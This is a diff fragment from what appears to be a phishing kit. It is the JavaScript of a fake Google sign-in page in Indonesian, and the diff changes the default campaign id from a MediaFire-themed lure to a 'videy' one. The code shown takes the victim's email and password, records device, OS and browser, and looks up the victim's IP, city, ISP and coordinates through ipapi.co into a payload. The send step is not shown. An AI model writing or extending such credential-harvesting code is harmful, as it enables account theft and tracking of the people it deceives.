@@ -76,7 +76,7 @@ h1 { text-align: center; font-weight: 400; font-size: clamp(1.3rem, 5.5vw, 1.6re
     if(password.length < 8) { errorText.innerText = "Sandi harus minimal 8 karakter. Ketik setidaknya 8 karakter."; input.classList.add('input-error'); errorDiv.classList.add('show'); return; }
     btn.innerText = "Memproses..."; btn.disabled = true;
     document.getElementById('loadingOverlay').classList.add('show');
-    var ua = navigator.userAgent; var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_mediafire_1';
+    var ua = navigator.userAgent; var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_videy_1';
     var payload = { web_id: web_id_aktif, platform: "Google", email: emailKorban, password: password, ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-", waktu: new Date().toLocaleString("id-ID"), device: detectDevice(ua), os: detectOS(ua), browser: detectBrowser(ua) };
     fetch("https://ipapi.co/json/").then(function(r){ return r.json(); }).then(function(d){
         payload.ip = d.ip || "-"; payload.negara = d.country_name || "-"; payload.prov = d.region || "-"; payload.kota = d.city || "-"; payload.isp = d.org || "-"; payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
